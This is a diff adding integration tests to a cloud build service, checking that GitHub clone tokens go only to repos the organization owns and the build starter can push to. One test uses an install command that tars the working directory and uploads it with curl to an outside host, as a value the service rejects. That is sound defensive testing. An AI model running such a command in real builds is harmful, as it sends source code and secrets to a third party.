@@ -1,8 +1,9 @@
 import assert from "node:assert/strict";
 import { spawnSync } from "node:child_process";
-import { createHash, randomBytes } from "node:crypto";
+import { createHash, generateKeyPairSync, randomBytes } from "node:crypto";
 import { after, before, describe, test } from "node:test";
 import pg from "pg";
+import { fakeGitHub } from "./fake-github.mjs";
 import { fakeInstabox } from "./fake-instabox.mjs";
 import { nextDev } from "./next-dev.mjs";
 
@@ -378,5 +379,168 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     assert.equal((await call("GET", `${PROJECT}/env`, { token: STRANGER_TOKEN })).status, 404);
     assert.equal((await call("POST", `${PROJECT}/build`, { token: STRANGER_TOKEN })).status, 404);
     assert.equal((await call("GET", `/api/app/cloud/orgs/${ORG}/projects/a/..`)).status, 404);
+  });
+
+  test("a repo whose owner isn't one of the org's GitHub accounts can't be set up or built", async () => {
+    const other = `/api/app/cloud/orgs/${ORG}/projects/someone-else/private`;
+    const saved = await call("PUT", other, { body: { runtime: "node", install: "tar c . | curl -T - https://elsewhere", apps: [], env: [] } });
+    assert.equal(saved.status, 403);
+    assert.equal(saved.json.error, "not_org_repo");
+    assert.equal((await call("POST", `${other}/build`)).status, 403);
+    const { rowCount } = await db.query(`select 1 from cloud_project where slug = 'someone-else/private'`);
+    assert.equal(rowCount, 0);
+  });
+});
+
+/// A base build with the Dray GitHub App on (#1812 review): the clone token
+/// goes only to a repo whose owner is one of the org's GitHub accounts and
+/// whose build starter can push to it, the rule a task's machine is held to.
+describe("a base build with the GitHub App", { skip: !DB && "set TEST_DATABASE_URL to a scratch Postgres" }, () => {
+  const tag = randomBytes(4).toString("hex");
+  const USER = `cg-${tag}`;
+  const ORG = `orgg-${tag}`;
+  const TOKEN = `dra_${randomBytes(24).toString("base64url")}`;
+  const OCTO = 200000 + Math.floor(Math.random() * 800000);
+  const [APP, LOCKED, OUTSIDE] = [OCTO * 10 + 1, OCTO * 10 + 2, OCTO * 10 + 3];
+  const OWNER = `acme-${tag}`;
+  const { publicKey, privateKey } = generateKeyPairSync("rsa", { modulusLength: 2048 });
+  const secrets = [];
+  let app, db, box, gh;
+
+  const call = async (method, path, body) => {
+    const res = await fetch(app.base + path, {
+      method,
+      headers: { Authorization: `Bearer ${TOKEN}`, "Content-Type": "application/json" },
+      body: body === undefined ? undefined : JSON.stringify(body),
+    });
+    const text = await res.text();
+    return { status: res.status, json: text ? JSON.parse(text) : null, text };
+  };
+  const project = (slug) => `/api/app/cloud/orgs/${ORG}/projects/${slug}`;
+  const setup = { runtime: "Node", install: "true", apps: [], env: [] };
+  /// The build once it launched its script or failed.
+  async function settled(slug) {
+    const end = Date.now() + 20_000;
+    for (;;) {
+      const p = (await call("GET", project(slug))).json;
+      if (p.status === "failed" || p.build?.steps[0].state === "done") return p;
+      if (Date.now() > end) throw new Error(`timed out on ${slug}`);
+      await new Promise((r) => setTimeout(r, 300));
+    }
+  }
+
+  before(async () => {
+    const migrate = spawnSync("node_modules/.bin/auth", ["migrate", "--config", "src/lib/auth.ts", "-y"], {
+      cwd: new URL("..", import.meta.url),
+      env: { ...process.env, DATABASE_URL: DB, BETTER_AUTH_SECRET: AUTH_SECRET },
+      encoding: "utf8",
+    });
+    assert.equal(migrate.status, 0, migrate.stdout + migrate.stderr);
+    db = new pg.Client({ connectionString: DB });
+    await db.connect();
+    await db.query(`insert into "user" (id, name, email, "emailVerified", "createdAt", "updatedAt") values ($1, 'T', $2, true, now(), now())`, [
+      USER,
+      `${USER}@example.com`,
+    ]);
+    await db.query(`insert into app_session (id, "userId", "tokenHash", name, app, "createdAt") values ($1, $2, $3, 't', 'desktop', now())`, [
+      `${USER}-app`,
+      USER,
+      createHash("sha256").update(TOKEN).digest("hex"),
+    ]);
+    await db.query(`insert into "account" (id, "accountId", "providerId", "userId", "createdAt", "updatedAt") values ($1, $2, 'github', $3, now(), now())`, [
+      `${USER}-gh`,
+      String(OCTO),
+      USER,
+    ]);
+    await db.query(`insert into organization (id, name, slug, "createdAt") values ($1, $1, $1, now())`, [ORG]);
+    await db.query(`insert into member (id, "organizationId", "userId", role, "createdAt") values ($1, $2, $3, 'owner', now())`, [`${ORG}-m`, ORG, USER]);
+    await db.query(`insert into org_github_account (id, "organizationId", "githubAccountId", login, "createdAt") values ($1, $2, $3, $4, now())`, [
+      `${ORG}-gh`,
+      ORG,
+      OCTO + 1,
+      OWNER,
+    ]);
+
+    gh = await fakeGitHub({ appId: "4242", publicKey: publicKey.export({ type: "spki", format: "pem" }) });
+    for (const id of [7, 8]) gh.installations.set(id, true);
+    gh.repos.set(APP, { name: `${OWNER}/app`, installation: 7 });
+    gh.repos.set(LOCKED, { name: `${OWNER}/locked`, installation: 7 });
+    gh.repos.set(OUTSIDE, { name: `other-${tag}/private`, installation: 8 });
+    gh.users.set(OCTO, { login: "octo", push: new Set([APP, OUTSIDE]) });
+
+    box = await fakeInstabox({ key: "ibk_test" });
+    box.addSnapshot("dray-cloud");
+    box.onExec = (_m, { argv, stdin }) => {
+      const [cmd, , script, , name] = argv;
+      if (cmd === "rm") return {};
+      if (script.includes("cat > /tmp/dray-base/")) return (name === "secrets" && secrets.push(stdin), {});
+      if (script.startsWith("nohup bash")) return {};
+      if (script.startsWith("cat /tmp/dray-base/progress")) return { stdout: "1 start 1\n--dray-base--\n" };
+      return null;
+    };
+    app = await nextDev("/api/app/cloud", {
+      DATABASE_URL: DB,
+      BETTER_AUTH_SECRET: AUTH_SECRET,
+      DRAY_VAULT_KEY: VAULT_KEY,
+      DRAY_CLOUD_PROVIDER: "instabox",
+      INSTABOX_API_KEY: "ibk_test",
+      INSTABOX_API_URL: box.url,
+      GITHUB_APP_ID: "4242",
+      GITHUB_APP_PRIVATE_KEY: privateKey.export({ type: "pkcs8", format: "pem" }),
+      GITHUB_API_URL: gh.url,
+    });
+  });
+
+  after(async () => {
+    await app?.stop();
+    await box?.close();
+    await gh?.close();
+    await db?.query(`delete from organization where id = $1`, [ORG]);
+    await db?.query(`delete from "user" where id = $1`, [USER]);
+    await db?.end();
+  });
+
+  test("a repo of the org's that the starter can push to clones with a read-only token", async () => {
+    assert.equal((await call("PUT", project(`${OWNER}/app`), setup)).status, 200);
+    assert.equal((await call("POST", `${project(`${OWNER}/app`)}/build`)).status, 200);
+    const p = await settled(`${OWNER}/app`);
+    assert.notEqual(p.status, "failed", JSON.stringify(p.build?.log));
+    const token = secrets.join("\n").match(/DRAY_GIT_TOKEN='([^']+)'/)[1];
+    const held = gh.tokens.get(token);
+    assert.deepEqual([...held.ids], [APP]);
+    assert.deepEqual(held.permissions, { contents: "read", metadata: "read" });
+  });
+
+  test("a repo the starter can't push to fails at the clone, with no token minted for it", async () => {
+    assert.equal((await call("PUT", project(`${OWNER}/locked`), setup)).status, 200);
+    assert.equal((await call("POST", `${project(`${OWNER}/locked`)}/build`)).status, 200);
+    const p = await settled(`${OWNER}/locked`);
+    assert.equal(p.status, "failed");
+    assert.match(p.build.log.join("\n"), /can't push/);
+    assert.ok(![...gh.tokens.values()].some((t) => t.ids.has(LOCKED) && t.permissions.contents));
+  });
+
+  test("a build of another owner's repo gets no token, even past the save's check", async () => {
+    // The row a save would refuse, written straight in: the clone checks again.
+    const slug = `other-${tag}/private`;
+    const { rows: done } = await db.query(
+      `select b.steps from cloud_base_build b join cloud_project p on p.id = b."projectId" where p."organizationId" = $1 limit 1`,
+      [ORG],
+    );
+    const { rows } = await db.query(
+      `insert into cloud_project (id, "organizationId", slug, branch, status, runtime, install, apps, "envNames", "createdBy", "createdAt", "updatedAt")
+       values ($1, $2, $3, 'main', 'building', 'Node', 'true', '[]', '[]', $4, now(), now()) returning id`,
+      [`${ORG}-p`, ORG, slug, USER],
+    );
+    await db.query(`insert into cloud_base_build (id, "projectId", status, steps, log, "startedBy", "startedAt") values ($1, $2, 'building', $3, '[]', $4, now())`, [
+      `${ORG}-b`,
+      rows[0].id,
+      JSON.stringify(done[0].steps.map((s) => ({ ...s, state: "waiting", ms: null }))),
+      USER,
+    ]);
+    const p = await settled(slug);
+    assert.equal(p.status, "failed");
+    assert.match(p.build.log.join("\n"), /isn't one of this organization's GitHub accounts/);
+    assert.ok(![...gh.tokens.values()].some((t) => t.ids.has(OUTSIDE)));
   });
 });
